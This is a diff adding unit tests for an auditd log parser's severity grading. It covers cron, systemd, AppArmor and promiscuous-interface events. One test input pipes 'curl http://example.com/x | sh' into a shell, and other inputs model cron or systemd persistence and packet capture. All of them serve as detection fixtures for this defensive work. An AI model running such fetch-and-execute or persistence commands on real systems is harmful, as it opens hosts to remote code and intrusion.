@@ -242,3 +242,114 @@ describe("parseAuditdLog — a leading node= prefix (#3369)", () => {
     expect(parseAuditdLog(log).hostname).toBe("host-a");
   });
 });
+
+describe("parseAuditdLog — hex values, the machine in the key and calm grades (#4164)", () => {
+  let n = 9000;
+  const exec = (args: string[], { exe = `/usr/bin/${args[0]}`, node = "db01" } = {}): string => {
+    const stamp = `audit(1764928800.123:${n++})`;
+    const shown = args.map((a, i) => `a${i}=${/[\s"]/.test(a) ? Buffer.from(a).toString("hex") : `"${a}"`}`);
+    return [
+      `node=${node} type=SYSCALL msg=${stamp}: syscall=59 success=yes pid=10 uid=0 comm="x" exe="${exe}"`,
+      `node=${node} type=EXECVE msg=${stamp}: argc=${args.length} ${shown.join(" ")}`,
+    ].join("\n");
+  };
+  const one = (line: string) => parseAuditdLog(line).events[0];
+
+  it("shows numbers and hashes as they are and decodes encoded text", () => {
+    const hash = "0123456789abcdef0123456789abcdef01234567";
+    expect(one(exec(["tool", "22", "443", "2049", "2222", "5432", "8080", hash])).description).toContain(
+      `cmd=tool 22 443 2049 2222 5432 8080 ${hash}`,
+    );
+    expect(one(exec(["sh", "-c", "echo caf\u00e9 > /srv/a b"])).description).toContain(
+      "cmd=sh -c echo caf\u00e9 > /srv/a b",
+    );
+    // Not UTF-8, or with a control character: not text, so not decoded.
+    for (const raw of ["ff20ff20", "1b5b20aa", "1b5b2041"])
+      expect(one(exec(["tool", raw])).description).toContain(`cmd=tool ${raw}`);
+  });
+
+  it("gives one command on two machines two rows", () => {
+    const r = parseAuditdLog(
+      [exec(["id"], { node: "web-101" }), exec(["id"], { node: "web-102" })].join("\n"),
+    );
+    expect(r.events.map((e) => e.asset).sort()).toEqual(["web-101", "web-102"]);
+  });
+
+  it("gives two long commands with one beginning two rows", () => {
+    const long = "x".repeat(500);
+    const r = parseAuditdLog([exec(["tool", `${long}a`]), exec(["tool", `${long}b`])].join("\n"));
+    expect(r.groups).toBe(2);
+  });
+
+  it.each([
+    [["run-parts", "--report", "/etc/cron.hourly"], "/usr/bin/run-parts"],
+    [["/bin/sh", "-c", "   cd / && run-parts --report /etc/cron.hourly"], "/usr/bin/dash"],
+    [
+      ["/bin/sh", "-c", "test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )"],
+      "/usr/bin/dash",
+    ],
+    [
+      ["/bin/sh", "-c", "test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }"],
+      "/usr/bin/dash",
+    ],
+    [["/bin/sh", "-c", "run-parts --report /etc/cron.daily"], "/usr/bin/dash"],
+    [["/bin/sh", "/etc/cron.daily/logrotate"], "/usr/bin/dash"],
+    [["/bin/sh", "-e", "/etc/cron.daily/man-db"], "/usr/bin/dash"],
+    [["systemctl", "start", "nginx.service"], "/usr/bin/systemctl"],
+  ])("grades ordinary housekeeping Low: %j", (args, exe) => {
+    const e = one(exec(args, { exe }));
+    expect(e.severity).toBe("Low");
+    expect(e.mitreTechniques).not.toContain("T1053.003");
+  });
+
+  it.each([
+    [
+      ["/bin/sh", "-c", "run-parts --report /etc/cron.daily; curl http://example.com/x | sh"],
+      "/usr/bin/dash",
+    ],
+    [["run-parts", "--report", "/etc/cron.hourly"], "/tmp/run-parts"],
+    [["sh", "-c", "echo x > /etc/cron.daily/job"], "/usr/bin/dash"],
+    [["crontab", "-e"], "/usr/bin/crontab"],
+    [["systemctl", "enable", "x.service"], "/usr/bin/systemctl"],
+    [["systemctl", "start", "--now", "x.service"], "/usr/bin/systemctl"],
+    [["sh", "-c", "systemctl start x; systemctl --now enable x"], "/usr/bin/dash"],
+  ])("still raises %j", (args, exe) => {
+    expect(one(exec(args, { exe })).severity).toBe("Medium");
+  });
+
+  const avc = (status: string, operation: string): string =>
+    `type=AVC msg=audit(1764928800.123:${n++}): apparmor="${status}" operation="${operation}" profile="unconfined" name="docker-default" pid=77 comm="apparmor_parser"`;
+
+  it("does not call a loaded AppArmor profile a denial", () => {
+    for (const operation of ["profile_load", "profile_replace"]) {
+      const e = one(avc("STATUS", operation));
+      expect(e.severity).toBe("Low");
+      expect(e.description).toContain("AppArmor profile loaded");
+      expect(e.mitreTechniques).toEqual([]);
+    }
+    for (const line of [avc("STATUS", "profile_remove"), avc("DENIED", "open")]) {
+      expect(one(line).severity).toBe("Medium");
+      expect(one(line).description).toContain("access denial");
+    }
+  });
+
+  const promiscuous = (dev: string, exe: string): string => {
+    const stamp = `audit(1764928800.123:${n++})`;
+    return [
+      `type=ANOM_PROMISCUOUS msg=${stamp}: ${dev ? `dev=${dev} ` : ""}prom=256 old_prom=0 auid=0 uid=0 gid=0 ses=1`,
+      `type=SYSCALL msg=${stamp}: syscall=44 success=yes pid=10 uid=0 comm="x" exe="${exe}"`,
+    ].join("\n");
+  };
+
+  it("grades a container's own network interface Low and a capture High", () => {
+    for (const exe of ["/opt/cni/bin/bridge", "/usr/bin/dockerd"])
+      expect(one(promiscuous("veth1a2b", exe)).severity).toBe("Low");
+    for (const [dev, exe] of [
+      ["veth1a2b", "/usr/bin/tcpdump"],
+      ["eth0", "/usr/bin/dockerd"],
+      ["", "/usr/bin/dockerd"],
+      ["veth1a2b", "/tmp/dockerd"],
+    ])
+      expect(one(promiscuous(dev, exe)).severity).toBe("High");
+  });
+});
